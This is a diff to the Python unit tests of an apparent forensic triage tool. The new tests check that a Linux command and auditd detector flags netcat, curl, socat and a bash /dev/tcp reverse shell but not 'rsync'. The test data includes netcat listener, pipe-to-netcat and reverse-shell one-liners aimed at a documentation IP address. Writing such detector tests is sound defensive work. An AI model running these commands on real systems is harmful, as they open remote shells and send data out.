@@ -10,7 +10,11 @@ import unittest
 from pathlib import Path
 from xml.sax.saxutils import escape, quoteattr
 
-from rapidtriage.artifacts.linux import LinuxSystemArtifactsProvider
+from rapidtriage.artifacts.linux import (
+    LinuxSystemArtifactsProvider,
+    auditd_risk_flags,
+    command_risk_flags,
+)
 from rapidtriage.artifacts.windows.eventlog import WindowsEventLogProvider
 from rapidtriage.artifacts.windows.execution.amcache import (
     build_amcache_schema_row_record,
@@ -276,6 +280,19 @@ class ExecutionTraceTests(unittest.TestCase):
         self.assertEqual(len(run_rows(rows)[0]["execution.cross_mismatch"]), 1)
 
 class LinuxServiceTests(unittest.TestCase):
+    def test_rsync_is_no_netcat(self) -> None:
+        """crontab(5) command field: "nc " inside "rsync " or "sync " is not the program nc."""
+        self.assertEqual(command_risk_flags("rsync -a /srv backup:/srv && sync ; "), [])
+        for command in ("nc -l 4444", "/usr/bin/nc 203.0.113.9 4444", "cat x|nc 203.0.113.9 4444", "bash -c 'bash -i >&/dev/tcp/203.0.113.9/1'"):
+            self.assertEqual(command_risk_flags(command), ["suspicious-command-token"], command)
+
+    def test_audit_record_of_rsync_is_no_netcat(self) -> None:
+        """auditd SYSCALL record: comm= and exe= name the program; "nc" inside another word is not nc."""
+        self.assertEqual(auditd_risk_flags({"comm": "rsync", "exe": "/usr/bin/rsync", "raw_preview": 'comm="rsync" exe="/usr/bin/rsync"'}), [])
+        for program in ("nc", "curl", "socat"):
+            record = {"comm": program, "exe": f"/usr/bin/{program}", "raw_preview": f'comm="{program}"'}
+            self.assertEqual(auditd_risk_flags(record), ["suspicious-command-token"], program)
+
     def test_service_unit_reaches_the_autorun_rule_with_its_command(self) -> None:
         """systemd.service(5): ExecStart= may appear several times; the collector keeps each as a list item."""
         with tempfile.TemporaryDirectory() as temp:
